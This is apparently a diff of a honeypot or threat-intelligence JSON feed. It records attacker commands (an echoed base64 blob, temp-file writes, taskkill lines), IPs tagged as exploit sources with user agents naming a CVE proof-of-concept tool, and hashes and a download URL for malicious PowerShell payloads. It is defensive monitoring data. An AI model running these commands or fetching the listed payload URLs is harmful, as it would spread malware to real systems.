       "command": "echo siq+Ks0q1SrdKu4q/SoIKxgrHSskKy0rTitYK2EraCuJK6wr0yvfK+Yr/ysSLBosMCw2LEUsTSxGLQMAAQAIAAIACwAFAAwADgANABQADwAWABMAGAAUABsAHwAdACAAIQAhACIAIgAjACMAJAAkACoAJQAxACYANgAnAD4AKABAACkAQgAqAE0AKwBOACwAUwAtAFYALgBYAC8AYwAwAGUAMQBnADIAagAzAHYANAB4ADU",
       "category": "other",
       "times_seen": 1,
       "distinct_sources": 1,
       "first_seen": "2026-12-27",
       "last_seen": "2026-12-27",
+      "answered_by": "canned"
+    },
+    {
+      "command": "echo spawn\u003eC:\\Windows\\Temp\\t1.txt",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
       "answered_by": "canned"
     },
     {
@@ -112264,6 +112480,15 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-25",
       "last_seen": "2026-12-25",
+      "answered_by": "canned"
+    },
+    {
+      "command": "echo wmi\u003eC:\\Windows\\Temp\\t3.txt",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
       "answered_by": "canned"
     },
     {
@@ -123427,6 +123652,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "taskkill /F /PID 11912 /PID 9756 \u003enul 2\u003e\u00261",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
       "command": "taskkill /F /PID 11948 \u003enul 2\u003e\u00261",
       "category": "other",
       "times_seen": 1,
@@ -124210,6 +124444,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "taskkill /F /PID 6172 \u003enul 2\u003e\u00261",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
       "command": "taskkill /F /PID 6208 \u003enul 2\u003e\u00261",
       "category": "other",
       "times_seen": 1,
@@ -124450,6 +124693,15 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-28",
       "last_seen": "2026-12-28",
+      "answered_by": "canned"
+    },
+    {
+      "command": "taskkill /F /PID 6920 \u003enul 2\u003e\u00261",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
       "answered_by": "canned"
     },
     {
@@ -125056,6 +125308,15 @@
       "answered_by": "canned"
     },
     {
+      "command": "taskkill /F /PID 8492 \u003enul 2\u003e\u00261",
+      "category": "other",
+      "times_seen": 1,
+      "distinct_sources": 1,
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "answered_by": "canned"
+    },
+    {
       "command": "taskkill /F /PID 8516 \u003enul 2\u003e\u00261",
       "category": "other",
       "times_seen": 1,
@@ -125197,15 +125458,6 @@
       "distinct_sources": 1,
       "first_seen": "2026-12-29",
       "last_seen": "2026-12-29",
-      "answered_by": "canned"
-    },
-    {
-      "command": "taskkill /F /PID 9136 \u003enul 2\u003e\u00261",
-      "category": "other",
-      "times_seen": 1,
-      "distinct_sources": 1,
-      "first_seen": "2026-12-28",
-      "last_seen": "2026-12-28",
       "answered_by": "canned"
     },
     {
@@ -139055,7 +139307,7 @@
       "ip": "102.180.5.218",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 17,
+      "requests": 21,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
@@ -139691,7 +139943,7 @@
       "ip": "103.90.159.62",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 5,
+      "requests": 194,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
@@ -139831,7 +140083,7 @@
       "ip": "107.155.89.199",
       "first_seen": "2026-12-29",
       "last_seen": "2026-12-30",
-      "requests": 37,
+      "requests": 71,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36",
@@ -139933,7 +140185,7 @@
       "ip": "108.170.1.162",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 66,
+      "requests": 100,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36"
@@ -140566,7 +140818,7 @@
       "ip": "123.176.42.82",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 348,
+      "requests": 744,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
@@ -140666,7 +140918,7 @@
       "ip": "128.14.224.248",
       "first_seen": "2026-12-19",
       "last_seen": "2026-12-30",
-      "requests": 20396,
+      "requests": 20512,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
@@ -140677,7 +140929,7 @@
       "ip": "129.148.23.32",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 56,
+      "requests": 63,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
@@ -140710,7 +140962,7 @@
       "ip": "129.159.52.54",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 103,
+      "requests": 197,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
@@ -140831,7 +141083,7 @@
       "ip": "132.148.128.20",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 49,
+      "requests": 54,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
@@ -140876,7 +141128,7 @@
       "ip": "136.0.251.197",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 9,
+      "requests": 131,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
@@ -141066,7 +141318,7 @@
       "ip": "139.167.244.154",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 9,
+      "requests": 13,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
@@ -141077,7 +141329,7 @@
       "ip": "14.139.120.76",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 161,
+      "requests": 165,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
@@ -141355,7 +141607,7 @@
       "ip": "146.70.117.62",
       "first_seen": "2026-12-19",
       "last_seen": "2026-12-30",
-      "requests": 55686,
+      "requests": 55996,
       "kind": "exploit",
       "user_agents": [
         "nemesiis-cve-2026-142748-poc"
@@ -141530,7 +141782,7 @@
       "ip": "15.218.173.4",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 140,
+      "requests": 145,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
@@ -141541,7 +141793,7 @@
       "ip": "150.129.107.32",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 211,
+      "requests": 219,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
@@ -141832,7 +142084,7 @@
       "ip": "161.0.177.253",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 136,
+      "requests": 137,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
@@ -142143,7 +142395,7 @@
       "ip": "166.157.184.12",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 8,
+      "requests": 57,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
@@ -142258,7 +142510,7 @@
       "ip": "169.239.180.219",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 113,
+      "requests": 117,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
@@ -142962,7 +143214,7 @@
       "ip": "177.190.76.107",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 252,
+      "requests": 260,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
@@ -142984,7 +143236,7 @@
       "ip": "177.244.39.210",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 10,
+      "requests": 15,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
@@ -143003,7 +143255,7 @@
       "ip": "177.73.36.130",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 170,
+      "requests": 174,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
@@ -143074,10 +143326,21 @@
       "ip": "179.27.99.91",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 31,
+      "requests": 36,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
+      ],
+      "source": "observed"
+    },
+    {
+      "ip": "179.43.131.108",
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "requests": 39,
+      "kind": "exploit",
+      "user_agents": [
+        "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36"
       ],
       "source": "observed"
     },
@@ -143208,7 +143471,7 @@
       "ip": "182.18.140.113",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 34,
+      "requests": 40,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36"
@@ -143252,7 +143515,7 @@
       "ip": "182.77.57.179",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 170,
+      "requests": 264,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
@@ -143263,7 +143526,7 @@
       "ip": "183.82.107.228",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 10,
+      "requests": 14,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
@@ -143285,7 +143548,7 @@
       "ip": "184.154.76.80",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 14,
+      "requests": 19,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
@@ -143542,7 +143805,7 @@
       "ip": "185.255.89.94",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 18,
+      "requests": 22,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
@@ -143768,7 +144031,7 @@
       "ip": "187.92.71.174",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 53,
+      "requests": 56,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
@@ -144005,7 +144268,7 @@
       "ip": "189.89.147.242",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 16,
+      "requests": 20,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
@@ -144060,7 +144323,7 @@
       "ip": "190.117.218.173",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 139,
+      "requests": 148,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
@@ -144171,7 +144434,7 @@
       "ip": "190.61.58.114",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 8,
+      "requests": 21,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
@@ -144516,7 +144779,7 @@
       "ip": "194.165.16.21",
       "first_seen": "2026-12-19",
       "last_seen": "2026-12-30",
-      "requests": 1316,
+      "requests": 1922,
       "kind": "exploit",
       "user_agents": [
         "nemesiis-cve-2026-142748-poc"
@@ -145937,7 +146200,7 @@
       "ip": "196.202.39.18",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 20,
+      "requests": 25,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
@@ -146030,7 +146293,7 @@
       "ip": "197.3.7.148",
       "first_seen": "2026-12-27",
       "last_seen": "2026-12-30",
-      "requests": 121,
+      "requests": 124,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0",
@@ -146054,6 +146317,17 @@
       "first_seen": "2026-12-20",
       "last_seen": "2026-12-22",
       "requests": 16,
+      "kind": "exploit",
+      "user_agents": [
+        "nemesiis-cve-2026-142748-c/1.0"
+      ],
+      "source": "observed"
+    },
+    {
+      "ip": "198.34.98.22",
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "requests": 5,
       "kind": "exploit",
       "user_agents": [
         "nemesiis-cve-2026-142748-c/1.0"
@@ -146209,7 +146483,7 @@
       "ip": "2.139.229.250",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 197,
+      "requests": 205,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
@@ -146242,7 +146516,7 @@
       "ip": "2.27.12.86",
       "first_seen": "2026-12-21",
       "last_seen": "2026-12-30",
-      "requests": 4576,
+      "requests": 4600,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0",
@@ -146558,7 +146832,7 @@
       "ip": "201.158.107.162",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 11,
+      "requests": 21,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
@@ -146569,7 +146843,7 @@
       "ip": "201.159.106.130",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 264,
+      "requests": 279,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
@@ -146596,7 +146870,7 @@
       "ip": "201.168.105.194",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 309,
+      "requests": 312,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
@@ -146607,7 +146881,7 @@
       "ip": "201.252.170.11",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 167,
+      "requests": 172,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
@@ -146722,7 +146996,7 @@
       "ip": "202.63.242.236",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 96,
+      "requests": 216,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
@@ -147372,7 +147646,7 @@
       "ip": "211.37.175.23",
       "first_seen": "2026-12-24",
       "last_seen": "2026-12-30",
-      "requests": 22330,
+      "requests": 23367,
       "kind": "exploit",
       "user_agents": [
         "curl/8.5.0"
@@ -147567,7 +147841,7 @@
       "ip": "213.6.39.213",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 17,
+      "requests": 100,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
@@ -147781,7 +148055,7 @@
       "ip": "218.145.52.174",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 5,
+      "requests": 10,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
@@ -147815,6 +148089,17 @@
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0"
+      ],
+      "source": "observed"
+    },
+    {
+      "ip": "222.165.190.8",
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "requests": 4,
+      "kind": "exploit",
+      "user_agents": [
+        "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
       ],
       "source": "observed"
     },
@@ -147951,7 +148236,7 @@
       "ip": "24.178.103.26",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 21,
+      "requests": 35,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
@@ -147973,7 +148258,7 @@
       "ip": "27.56.147.224",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 26,
+      "requests": 30,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
@@ -147992,7 +148277,7 @@
       "ip": "27.73.52.134",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 149,
+      "requests": 226,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
@@ -148003,7 +148288,7 @@
       "ip": "27.73.52.138",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 158,
+      "requests": 227,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
@@ -148277,7 +148562,7 @@
       "ip": "38.247.134.145",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 71,
+      "requests": 76,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
@@ -148288,7 +148573,7 @@
       "ip": "38.255.59.142",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 315,
+      "requests": 432,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
@@ -149074,10 +149359,21 @@
       "source": "observed"
     },
     {
+      "ip": "45.9.17.167",
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "requests": 7,
+      "kind": "exploit",
+      "user_agents": [
+        "curl/8.5.0"
+      ],
+      "source": "observed"
+    },
+    {
       "ip": "46.100.34.163",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 203,
+      "requests": 429,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
@@ -149452,7 +149748,18 @@
       "ip": "5.195.107.50",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 197,
+      "requests": 347,
+      "kind": "exploit",
+      "user_agents": [
+        "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
+      ],
+      "source": "observed"
+    },
+    {
+      "ip": "5.195.235.190",
+      "first_seen": "2026-12-30",
+      "last_seen": "2026-12-30",
+      "requests": 4,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
@@ -149528,7 +149835,7 @@
       "ip": "50.249.216.141",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 359,
+      "requests": 369,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
@@ -149600,7 +149907,7 @@
       "ip": "51.79.172.58",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 4,
+      "requests": 8,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
@@ -149752,7 +150059,7 @@
       "ip": "54.203.182.169",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 18,
+      "requests": 22,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
@@ -149851,7 +150158,7 @@
       "ip": "58.169.76.130",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 80,
+      "requests": 131,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
@@ -150174,7 +150481,7 @@
       "ip": "65.39.73.69",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 313,
+      "requests": 318,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
@@ -150306,7 +150613,7 @@
       "ip": "74.15.98.238",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 145,
+      "requests": 154,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
@@ -150340,7 +150647,7 @@
       "ip": "74.208.183.76",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 29,
+      "requests": 33,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
@@ -150444,7 +150751,7 @@
       "ip": "75.37.129.223",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 269,
+      "requests": 273,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
@@ -150540,7 +150847,7 @@
       "ip": "77.89.39.219",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 200,
+      "requests": 396,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
@@ -150946,7 +151253,7 @@
       "ip": "84.45.190.250",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 110,
+      "requests": 114,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
@@ -150992,7 +151299,7 @@
       "ip": "84.50.108.114",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 5,
+      "requests": 6,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0",
@@ -151062,7 +151369,7 @@
       "ip": "85.185.159.77",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 212,
+      "requests": 216,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
@@ -151549,7 +151856,7 @@
       "ip": "93.123.59.167",
       "first_seen": "2026-12-30",
       "last_seen": "2026-12-30",
-      "requests": 9,
+      "requests": 108,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0 (Windows NT 6.1; WOW64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36"
@@ -151714,7 +152021,7 @@
       "ip": "95.214.181.8",
       "first_seen": "2026-12-24",
       "last_seen": "2026-12-30",
-      "requests": 148476,
+      "requests": 150120,
       "kind": "exploit",
       "user_agents": [
         "Mozilla/5.0",
@@ -152408,26 +152715,18 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "2faf9fcebe514a859d3c5e55523b94349072013c7a79024f492b80503adfe30d",
-      "file_name": "2j1b6qd728pxcp8h.ps1",
-      "type": "script",
-      "size": 96393,
-      "url": "https://sync.showopenai.com/i/2j1b6qd728pxcp8h.ps1",
-      "delivered_by": "NemesIIS"
-    },
-    {
-      "sha256": "cfad74a43ace470bac5d17bbed033d5c480fbd5e80f47db59f23fff2604f3d4b",
-      "file_name": "2j1b6qd728pxcp8h.ps1",
-      "type": "script",
-      "size": 19810,
-      "url": "https://sync.showopenai.com/i/2j1b6qd728pxcp8h.ps1",
-      "delivered_by": "NemesIIS"
-    },
-    {
       "sha256": "8f46dbd2305192c12ff9a6b65dcab6320d6f5e2cfcd941ec3961ac463db144ed",
       "file_name": "2j1b6qd728pxcp8h.ps1",
       "type": "script",
       "size": 96315,
+      "url": "https://sync.showopenai.com/i/2j1b6qd728pxcp8h.ps1",
+      "delivered_by": "NemesIIS"
+    },
+    {
+      "sha256": "522c69fdfb94c59c08792cca3bedccbcdc151d07f14ea2554c4bd18e150bd9c8",
+      "file_name": "2j1b6qd728pxcp8h.ps1",
+      "type": "script",
+      "size": 95978,
       "url": "https://sync.showopenai.com/i/2j1b6qd728pxcp8h.ps1",
       "delivered_by": "NemesIIS"
     },
@@ -152440,10 +152739,18 @@
       "delivered_by": "NemesIIS"
     },
     {
-      "sha256": "522c69fdfb94c59c08792cca3bedccbcdc151d07f14ea2554c4bd18e150bd9c8",
+      "sha256": "2faf9fcebe514a859d3c5e55523b94349072013c7a79024f492b80503adfe30d",
       "file_name": "2j1b6qd728pxcp8h.ps1",
       "type": "script",
-      "size": 95978,
+      "size": 96393,
+      "url": "https://sync.showopenai.com/i/2j1b6qd728pxcp8h.ps1",
+      "delivered_by": "NemesIIS"
+    },
+    {
+      "sha256": "cfad74a43ace470bac5d17bbed033d5c480fbd5e80f47db59f23fff2604f3d4b",
+      "file_name": "2j1b6qd728pxcp8h.ps1",
+      "type": "script",
+      "size": 19810,
